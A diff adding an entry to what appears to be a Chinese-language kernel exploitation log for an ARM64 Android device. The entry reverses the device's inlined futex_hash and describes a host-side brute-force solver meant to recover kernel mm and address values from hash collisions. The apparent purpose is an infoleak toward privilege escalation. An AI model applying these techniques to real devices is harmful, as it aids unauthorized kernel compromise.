@@ -11337,3 +11337,27 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
   2. 调 KS 参数：collisions/threads/stride、MM_STRUCT_SZ、mm slab order
   3. 若 KS 路线长期不通，可回到"栈印章 + 已知地址"路线，但需先有读原语
 ```
+
+## A709（round 1352）KS 哈希模型：本机字序已定死，但只到 4/16
+```
+【反汇编本机 futex_wake（ffffff80081904d4）里内联的 futex_hash】关键指令：
+  ldp w11,w8,[x29,#-28]   ; w11=[key-0x1c] w8=[key-0x18]
+  ldur w9,[x29,#-32]      ; w9 =[key-0x20]
+  ldp w12,w25,[x29,#-20]  ; w12=[key-0x14] w25=[key-0x10]
+  mov w10,#0xbeff; movk w10,#0xdead,lsl#16   ; JHASH_INITVAL=0xdeadbeef
+  add w10,w25,w10         ; base = 0xdeadbeef + 0x10 + w25  ⇒ (length<<2)=0x10 ⇒ length=4
+  add w8,w8,w10 ; add w9,w9,w10 ; add w10,w11,w10
+⇒ jhash2(4 words, initval=[key-0x10])
+  k[0]=[key-0x20]=address_lo  k[1]=[key-0x1c]=address_hi
+  k[2]=[key-0x18]=mm_lo       k[3]=[key-0x14]=mm_hi   ; initval = address & 0xfff
+  ⇒ **address 在前、mm 在后**（k40 的 alioth 模型相反）
+【PC 端求解（宿主，自写 ks_solver2.c，jhash2 length=4 + 本机字序）】
+  扫描 ffffffc000000000..ffffffc200000000 step=64 mask=0x7ff，9.4s 完成（16 核）
+  · k40 原字序(mm-first)：best = 0/16
+  · 本机字序(address-first)：best = **4/16**
+  · 再试页对齐变体：仍 4/16
+  ⇒ 模型方向对了（0/16 → 4/16，随机期望≈0.008/对），但还没到 16/16。
+【待试】offset 初值是否含 FUT_OFF_* 标志、mm 是否取 current->mm 的别名、或导出地址是 pile 地址而非 futex key。
+【附带】设备端 KS 每次都会把数据导出：/data/local/tmp/ks_collisions.txt（含 16 collision_addr）+ KS_TIMINGS rows=262142，
+  并等待 /data/local/tmp/ks_mm_answer.txt —— 即**设计上就支持 PC 求解**，刚好可以用宿主算力。
+```
